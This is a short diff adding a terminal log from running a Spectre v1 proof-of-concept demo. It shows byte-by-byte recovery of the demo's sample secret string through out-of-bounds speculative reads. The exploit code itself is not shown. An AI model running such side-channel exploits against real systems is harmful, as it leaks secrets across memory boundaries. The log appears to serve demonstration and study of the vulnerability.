@@ -1,0 +1,13 @@
+$ ./spectre   (flxwu/spectre-attack-demo, gcc -std=c99 -O0)
+Reading 100 bytes:
+Reading at malicious_x = 0xffffffffffffdfc8... Success: 0x54='T' score=2
+Reading at malicious_x = 0xffffffffffffdfc9... Success: 0x68='h' score=2
+Reading at malicious_x = 0xffffffffffffdfca... Success: 0x69='i' score=2
+Reading at malicious_x = 0xffffffffffffdfcb... Success: 0x73='s' score=2
+Reading at malicious_x = 0xffffffffffffdfcc... Success: 0x20=' ' score=2
+Reading at malicious_x = 0xffffffffffffdfcd... Success: 0x69='i' score=2
+Reading at malicious_x = 0xffffffffffffdfce... Success: 0x73='s' score=7
+... (continues; recovered bytes spell "This is some sample sensitive data...")
+Most bytes recovered with score=2 (single clean cache hit) => Spectre v1 SUCCESS.
+
+NOTE: this is an excerpt. The full run is in the terminal's tee'd ~/spectre_out.txt.
